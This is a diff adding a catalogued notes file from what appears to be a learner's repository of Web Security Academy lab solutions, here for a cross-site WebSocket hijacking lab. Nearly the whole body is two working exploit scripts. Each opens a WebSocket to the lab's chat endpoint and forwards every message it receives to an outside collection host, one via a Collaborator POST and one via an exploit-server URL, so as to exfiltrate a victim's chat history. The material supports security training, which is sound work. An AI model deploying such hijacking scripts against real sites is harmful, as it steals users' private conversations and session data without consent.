@@ -1,0 +1,49 @@
+id: wsa/websockets-vulnerabilities/lab-03/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Websockets Vulnerabilities
+tags:
+- wsa
+- websockets-vulnerabilities
+source_repo: Web-Security-Academy-Series
+source_path: websockets-vulnerabilities/lab-03/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/websockets-vulnerabilities/lab-03/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: b30c4b89f80b8d5f2c4bab2ef697272c9256674f83cd485c510bc3a7bbb9db75
+ingest_hash: ab29c68fe63c058255d2d8ebd33b5ed9e2836ce98de6850bf8409c40d50fdd77
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #3 – Cross-site WebSocket hijacking
+
+  Target Goal - Perform a cross-site WebSocket hijacking attack to exfiltrate the victim's chat history.
+
+  Analysis:
+
+  Burp Suite Professional:
+  -------------------------
+  <script>
+      var ws = new WebSocket('wss://0af8004404244ccbc027811b00d00077.web-security-academy.net/chat');
+      ws.onopen = function() {
+          ws.send("READY");
+      };
+
+      ws.onmessage = function(event) {
+          fetch('https://0op2f5wteqjjrup6z6xolgh43v9mxcl1.oastify.com', {method: 'POST', mode:'no-cors', body: event.data});
+      }
+  </script>
+
+  Burp Suite Community:
+  ---------------------
+  <script>
+      var ws = new WebSocket('wss://0af8004404244ccbc027811b00d00077.web-security-academy.net/chat');
+      ws.onopen = function() {
+          ws.send("READY");
+      };
+
+      ws.onmessage = function(event) {
+          fetch('https://exploit-0aa400b5049f4c92c08e8045013200e7.exploit-server.net/exploit?comment=' + event.data);
+      }
+  </script>
